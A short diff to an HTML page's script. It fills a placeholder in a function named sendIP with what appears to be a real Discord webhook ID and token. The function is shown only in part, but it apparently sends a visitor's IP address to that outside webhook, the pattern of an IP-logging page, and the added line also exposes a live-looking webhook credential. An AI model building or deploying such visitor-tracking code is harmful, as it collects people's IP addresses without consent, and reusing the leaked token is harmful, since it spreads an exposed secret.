@@ -47,7 +47,7 @@
 
     <script>
         async function sendIP() {
-            const webhookUrl = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID_HERE/YOUR_WEBHOOK_TOKEN_HERE"; 
+            const webhookUrl = "https://discord.com/api/webhooks/1417557757049045062/pmOdfTlXn01o5l4_k4CN9qxRi7coPMNkIIQID3r7wEkXcyg4feqXdgLn2V35nWNTR8lu"; 
             // ←←← REPLACE THIS WITH YOUR ACTUAL DISCORD WEBHOOK URL
 
             const btn = document.querySelector('button');
